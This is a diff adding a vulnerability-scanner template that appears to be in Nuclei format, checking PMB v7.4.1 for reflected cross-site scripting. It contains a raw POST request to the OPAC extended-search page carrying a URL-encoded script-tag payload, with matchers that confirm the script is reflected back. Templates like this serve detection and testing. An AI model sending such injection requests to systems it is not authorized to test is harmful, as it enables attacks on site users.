@@ -1,0 +1,42 @@
+id: pmb-xss
+info:
+  name: PMB v7.4.1 - Cross Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - pmb
+  - cms
+  - vuln
+requests:
+- raw:
+  - 'POST /pmb/opac_css/index.php?lvl=search_result&search_type_asked=extended_search HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    add_field=&search%5B%5D=f_1&op_0_f_1=EXACT&field_0_f_1%5B%5D=gang&explicit_search=1&search_xml_file=search_fields&delete_field=&launch_search=1&page=&no_search=0&ij6fm%22%3e%3cscript%3ealert(1337)%3c%2fscript%3evg9q6c4g1mk=1
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <script>alert(1337)</script>
+  - type: word
+    part: body
+    condition: or
+    words:
+    - PMB Group
+    - pmbDojo
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
